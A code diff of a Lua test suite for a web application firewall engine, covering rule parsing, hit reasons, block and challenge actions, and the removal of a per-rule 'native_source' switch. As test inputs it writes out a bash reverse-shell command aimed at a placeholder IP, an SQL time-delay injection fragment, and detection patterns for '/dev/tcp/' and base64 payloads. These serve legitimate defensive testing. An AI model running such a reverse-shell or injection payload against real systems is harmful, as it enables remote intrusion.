@@ -1,6 +1,6 @@
 -- Tests for the native WAF engine's reader in cfm_waf.lua (cfm-edge's
 -- $cfm_waf_hits, NATIVE-WAF.md phase 1): the line's parser, whose hits count, the
--- rules on a body's bytes without a Lua (401 to 405, 412, 414 to 417, 426, 431, 434 and 436 to
+-- rules on a body's bytes (401 to 405, 412, 414 to 417, 426, 431, 434 and 436 to
 -- 439: what check() does with the engine's answer, the gates that stay here, the words of a
 -- reason), 427 to 443, 614, and what is said of no answer.
 --
@@ -28,14 +28,6 @@ local function check(cond, msg)
 end
 
 local cfg = waf.get_config()
-do
-  local ships, sources = 0, cfg.native_source
-  for id in pairs(sources) do
-    assert(sources[id] == "native", id .. " ships at native")
-    ships = ships + 1
-  end
-  assert(ships == 138, ships)
-end
 
 local SET = "0123456789ab"
 local LINE = "v=1 set=" .. SET .. " done=1 416:PHP_FILE;t=raw_head;o=0;past=0"
@@ -149,7 +141,7 @@ local function ask(line, c, var)
 end
 local function at(id, tag, more, past) return (" %d:%s;t=raw;%so=%d;past=%d"):format(id, tag, more or "", past and 40020 or 0, past and 1 or 0) end
 
--- ── The rules on a body's bytes, whose Lua is gone ───────────────────────────
+-- ── The rules on a body's bytes ─────────────────────────────────────────────
 local MODES, native_req = require("cfm_waf_modes"), require("cfm_waf_native_request")
 waf._native_set_loaded(every)
 -- the tag, what the reason is; `form`: not on a page whose uploads are PHP by design
@@ -172,10 +164,11 @@ local BODY = {
   { 439, "NUMERIC_XOR_OBFUSCATION", "WAF_BACKDOOR:NUMERIC_XOR_OBFUSCATION", FORM, true },
 }
 local ASSET = "option=com_sppagebuilder&task=asset.uploadCustomIcon"
+local WHOLE = { [427] = true, [428] = true, [441] = true, [442] = true, [443] = true, [614] = true } -- cases of their own, below
 do
   local n, on = 1, {} -- 414 apart, below
   for _, r in ipairs(BODY) do n = n + 1; on[MODES[r[1]].name] = MODES[r[1]].mode end
-  for id in pairs(native_req.ALONE) do if not native_req.RULES[id] then n = n - 1 end end
+  for id in pairs(MODES) do if not native_req.RULES[id] and not WHOLE[id] then n = n - 1 end end
   check(n == 0, "each rule of a body's bytes is here: " .. n .. " more or fewer")
   set_only(on)
   for _, r in ipairs(BODY) do
@@ -225,7 +218,7 @@ end
 -- ── Who has the headline, and what each says ─────────────────────────────────
 do
   local on = {}
-  for id, m in pairs(MODES) do if native_req.ALONE[id] then on[m.name] = m.mode end end
+  for id, m in pairs(MODES) do if not WHOLE[id] then on[m.name] = m.mode end end
   set_only(on)
   local c = upload(MP, "a=1")
   -- the held ones wait for the armed: 402 of all these
@@ -453,10 +446,8 @@ do
     for _, h in ipairs(hits or {}) do out[#out + 1] = h.waf_rule_id .. " " .. h.reason .. " " .. h.action end
     return table.concat(out, "; "), action
   end
-  local engine = dofile("scripts/tests/waf_engine_stub.lua") -- these have no Lua
+  local engine = dofile("scripts/tests/waf_engine_stub.lua")
   engine.finds({ { "/dev/tcp/", 322, "BASH_TCP" }, { "and sleep(5)", 309, "SQLI_LEXICAL" }, { "a=pd9wahag", 304, "B64_SUPERGLOBAL" } })
-  local was = { cfg.native_source[427], cfg.native_source[428] }
-  cfg.native_source[427], cfg.native_source[428] = "native", "native"
   on()
   local n = #logged
   check(ask(" 427:SQL;t=field;k=q;o=40020;past=1") == "427 WAF_PADDED:SQL_PAST logonly", "427, past the window")
@@ -483,15 +474,12 @@ do
   r = ask(" 427:READ;t=field;k=a;o=20;past=0", { body = "a=1) and sleep(5)" })
   check(r:find("^309 ") and r:find("427 WAF_PADDED:READ", 1, true), "309 knows another word: " .. r)
   on()
-  -- no answer is no hit, and no Lua stands behind it
+  -- no answer is no hit
   check(ask("") == "" and ask(" nr=427,428") == "", "clean, not reported")
   local L = " 427:SQL;t=field;k=q;o=40020;past=1"
   check(ask(L, { skip_rule_ids = { [427] = true } }) == "", "excluded")
   check(ask(L, { critical_only = true }) == "", "critical_only")
   check(ask(L, { method = "PUT" }) == "", "a POST alone")
-  cfg.native_source[427] = "lua"
-  check(ask(L) == "", "switched off by its source")
-  cfg.native_source[427] = "native"
   waf.set_rule("rule_padded_field", "disabled")
   check(ask(L) == "", "disabled")
   waf.set_rule("rule_padded_field", "block")
@@ -501,8 +489,6 @@ do
   for id, name in pairs({ [441] = "rule_b64_deep_field", [442] = "rule_b64_deep_body", [443] = "rule_b64_deep_file" }) do
     check(shipped[id].mode == "logonly", id .. " ships logonly")
     set_only({ [name] = "logonly" })
-    local from = cfg.native_source[id]
-    cfg.native_source[id] = "native"
     check(ask(" " .. id .. ":DEEP2_PHP;t=field;k=q;o=40020;past=1") == id .. " WAF_B64_INJECT:DEEP2_PHP_PAST logonly", id .. " past the window")
     check(ask(" " .. id .. ":DEEP_SHELL;t=field;k=q;o=200;past=0") == id .. " WAF_B64_INJECT:DEEP_SHELL logonly", id .. " in it")
     set_only({ [name] = "logonly", rule_b64_injection = "logonly" })
@@ -511,7 +497,6 @@ do
     check(r:find("^304 ") and not r:find(tostring(id), 1, true), id .. " where 304 has hit: " .. r)
     r = ask(" " .. id .. ":DEEP_PHP;t=field;k=q;o=20;past=0", { body = "a=1" })
     check(r == id .. " WAF_B64_INJECT:DEEP_PHP logonly", id .. " where it has not: " .. r)
-    cfg.native_source[id] = from
   end
   -- whose word each is: a hit of any of these silences it, one of another rule does not
   local OWN = { SQL = { 301, 309, 319 }, LOOKUP = { 328 }, READ = { 305, 307, 701 }, SHELL = { 322, 323, 324, 325, 327 },
@@ -535,27 +520,21 @@ do
       end
     end
   end
-  local src441 = cfg.native_source[441]
   for _, id in ipairs({ 304, 338 }) do
     engine.says({ { id, TAG[id] } })
-    cfg.native_source[441] = "native"
     set_only({ rule_b64_deep_field = "logonly", [modes[id].name] = "logonly" })
     r = ask(" 441:DEEP_PHP;t=field;k=q;o=20;past=0")
     check(r:find("^" .. id) and not r:find("441", 1, true), "441 where " .. id .. " has hit: " .. r)
   end
-  cfg.native_source[441] = src441
   engine.gone()
   waf._native_set_loaded(every)
-  cfg.native_source[427], cfg.native_source[428] = was[1], was[2]
 end
 
 -- ── Rule 614: a rule that acts could not be asked about the body ─────────────
 do
   local shipped = require("cfm_waf_modes")
   check(shipped[614].mode == "challenge_v2" and not shipped[614].hold, "614 ships at challenge_v2")
-  local was, minute = {}, 900
-  local function from(id, src) was[id] = was[id] or cfg.native_source[id]; cfg.native_source[id] = src end
-  for _, id in ipairs({ 614, 402, 426, 434, 335, 10001 }) do from(id, "native") end
+  local minute = 900
   local function ask(line, more)
     local c = { uri = "/x", raw_uri = "/x", args = "", method = "POST", host = "t.example", ip = "192.0.2.1", cookie = "",
       body = "a=1", headers = { ["content-type"] = "application/x-www-form-urlencoded", ["content-length"] = "3" } }
@@ -618,13 +597,7 @@ do
   local INSTALL = { uri = "/wp-admin/update.php", raw_uri = "/wp-admin/update.php?action=upload-plugin", args = "action=upload-plugin" }
   check(ask(BODY, INSTALL) == "", "402 stands down on an installer")
   on({ rule_php_file_body = "block" })
-  from(416, "native")
   check(ask(body_of("402.416", 2), INSTALL) == SAID, "416 does not")
-  -- the Lua's own answer
-  on({ rule_auth_wp_checks = "block" })
-  check(ask(body_of("502", 1)) == SAID, "a rule that still has a Lua")
-  from(502, "lua")
-  check(ask(body_of("502", 1)) == "", "the Lua decides 502 here")
   -- a rule that ships at logonly and blocks on this node
   on({ rule_upload_content_whole = "block" })
   check(ask(body_of("426", 1)) == SAID, "426 blocks on this node")
@@ -642,13 +615,10 @@ do
   local out, action = ask(BODY)
   check(out == "614 WAF_UNREAD:BODY block" and action == "block", "at block it blocks: " .. out)
   on({ rule_upload_content = "block" })
-  cfg.native_source[614] = "lua"
-  check(ask(BODY) == "", "switched off by its source")
-  cfg.native_source[614] = "native"
   -- behind any other hit, a challenge of a high-risk family first of all: a cleared client is
   -- judged by the headline, and 614's says little
   local engine = dofile("scripts/tests/waf_engine_stub.lua")
-  engine.finds({ { "/dev/tcp/", 322, "BASH_TCP" } }) -- it has no Lua
+  engine.finds({ { "/dev/tcp/", 322, "BASH_TCP" } })
   on({ rule_upload_content = "block", rule_webshell_ping = "challenge_v2", rule_reverse_shell = "challenge_v2" })
   local all, act, reason = ask(BODY, { args = "a=bash -i >& /dev/tcp/1.2.3.4/1" })
   check(all:find("614 ", 1, true) and act == "challenge_v2" and reason:find("^WAF_RCE"), "the headline: " .. tostring(reason) .. " of " .. all)
@@ -661,7 +631,6 @@ do
   check(act == "block" and reason == "WAF_UNREAD:BODY", "a block is a block: " .. tostring(reason))
   engine.gone()
   check(waf.post_clearance_action("challenge_v2", "WAF_UNREAD:BODY", "logonly", "block") == "logonly", "once the challenge is solved it is logged")
-  for id, src in pairs(was) do cfg.native_source[id] = src end
 end
 
 -- ── No answer, for a reason of ours: counted, said once a minute ─────────────
@@ -702,12 +671,8 @@ do
   waf._native_set_loaded(function(_, _, id) return id == 614 and 0 or 1 end, function() return 17 end)
   check(ask(NONE .. " nr=402") == "-", "an engine without 614")
   waf._native_set_loaded(function(set) return (set == nil or set == SET) and 1 or 0 end, function() return 18 end)
-  -- a rule that this node keeps in Lua is not asked for; one without a Lua is
-  local src = {}
-  for id, s in pairs(cfg.native_source) do src[id] = s; cfg.native_source[id] = "lua" end
-  check(ask(NONE .. " nr=502") == "-", "every rule at lua")
-  check(ask(NONE .. " nr=402,502") == "rules:1" and ask(nil) == "body:1,rules:1", "402 has none")
-  for id, s in pairs(src) do cfg.native_source[id] = s end
+  check(ask(NONE .. " nr=99999") == "-", "no rule of ours")
+  check(ask(NONE .. " nr=402,99999") == "rules:1" and ask(nil) == "body:1,rules:1", "one of ours beside it")
   hour = hour + 2
   -- a worker without an engine: the check says that, not this
   waf._native_set_loaded(function() return 0 end, function() return 18 end)
@@ -743,54 +708,30 @@ do
   check(waf.native_state(SET, "99999999999999999999") == "waf=ok\nwaf_engine=1\nwaf_loaded=", "an id out of range")
 end
 
--- ── The operator's native_source: by rule ───────────────────────────────────
+-- ── The operator's file: an old native_source changes nothing, and says so ───
 do
-  local function load(over, more)
+  local function load(over)
     local keep = package.loaded["cfm_waf"]
-    package.loaded["cfm_waf"], package.loaded["cfm_waf_config"] = nil, { native_source = over }
-    for k, v in pairs(more or {}) do package.loaded["cfm_waf_config"][k] = v end
+    package.loaded["cfm_waf"], package.loaded["cfm_waf_config"] = nil, over
     local n = #logged
     local c = require("cfm_waf").get_config()
     package.loaded["cfm_waf"], package.loaded["cfm_waf_config"] = keep, nil
-    local lines = {}
-    for i = n + 1, #logged do if logged[i]:find("native_source", 1, true) then lines[#lines + 1] = logged[i] end end
-    return c.native_source, lines
+    return c, n
   end
-  local src, lines = load({ [501] = "shadow", [502] = "lua" })
-  check(src[501] == "shadow" and src[502] == "lua" and #lines == 0, "two rules set")
-  for id in pairs(cfg.native_source) do
-    check(id == 501 or id == 502 or src[id] == "native", id .. " stays as shipped: " .. tostring(src[id]))
+  for _, v in ipairs({ "lua", { [501] = "lua", [402] = "shadow" } }) do
+    local c, n = load({ native_source = v, rule_auth_burst = "logonly" })
+    check(c.native_source == nil and c.rule_auth_burst == "logonly", "native_source is no key, the others apply")
+    check(#logged == n + 1 and logged[#logged]:find("native_source ignored", 1, true), "one line: " .. tostring(logged[#logged]))
   end
-  src, lines = load({ [501] = "nativ", [311] = "native", ["502"] = "lua" })
-  check(src[501] == "native" and src[311] == nil and src["502"] == nil and src[502] == "native" and #lines == 3,
-    "a wrong word, a rule with no twin, a string key: " .. #lines)
-  check(lines[1] and (lines[1] .. lines[2] .. lines[3]):find("native_source[string 502] = lua ignored", 1, true),
-    "a string key says so: " .. tostring(lines[1]))
-  check(load("lua") == "lua", "the word lua: every rule the Lua's")
-  src, lines = load({ [104] = "native", [402] = "lua" })
-  check(src[104] == "native" and src[402] == "native" and #lines == 1
-    and lines[1]:find("native_source[402] = lua ignored: only cfm-edge's engine has this rule", 1, true),
-    "a rule without a Lua: " .. tostring(lines[1]))
-  src, lines = load({ [10017] = "native", [512] = "lua" })
-  check(src[10017] == "native" and src[512] == "lua" and #lines == 0, "10017 at native: " .. tostring(lines[1]))
-  for _, v in ipairs({ "native", "shadow", true, 1 }) do
-    src, lines = load(v)
-    check(type(src) == "table" and src[434] == "native" and #lines == 1, "native_source = " .. tostring(v) .. ": as shipped, logged")
-  end
-
-  -- the bytes of a body the Lua gets: the rules that still have a Lua go back to it
-  local det = require("cfm_waf_detectors")
-  local cut = det.BODY_CUT
-  check(cut == 32768, "the body the Lua gets: " .. tostring(cut))
-  for _, v in ipairs({ 65536, 16384 }) do
-    det.BODY_CUT = v
-    src, lines = load({ [402] = "native", [501] = "native" })
-    check(src[501] == "shadow" and src[10017] == "native" and src[104] == "native" and src[402] == "native" and #lines == 1 and lines[1]:find("CFM_WAF_BODY_MAX_LEN = " .. v, 1, true), "a body of " .. v)
-  end
-  det.BODY_CUT = cut
-  -- and how far they read is no key of cfm_waf_config.lua any more
+  local c, n = load({ block_ttl_sec = 5 })
+  check(c.block_ttl_sec == 5 and #logged == n, "nothing to say of any other")
+  require("cfm_waf_util").init(cfg)
+  require("cfm_waf_detectors").init(cfg, require("cfm_waf_util"))
+  -- how much of a body cfm.lua reads, as the engine is told
+  check(require("cfm_waf_detectors").BODY_CUT == 32768, "the body the edge reads")
+  -- and how far the rules read is no key of cfm_waf_config.lua
   for k in pairs(cfg) do
-    check(k == "uri_scan_len" or k == "max_scan_len" or k == "bad_ua_min_score" or not (k:find("scan_len$") or k:find("min_score$")), k .. ": whose limit?")
+    check(k == "max_scan_len" or k == "bad_ua_min_score" or not (k:find("scan_len$") or k:find("min_score$")), k .. ": whose limit?")
   end
 end
 
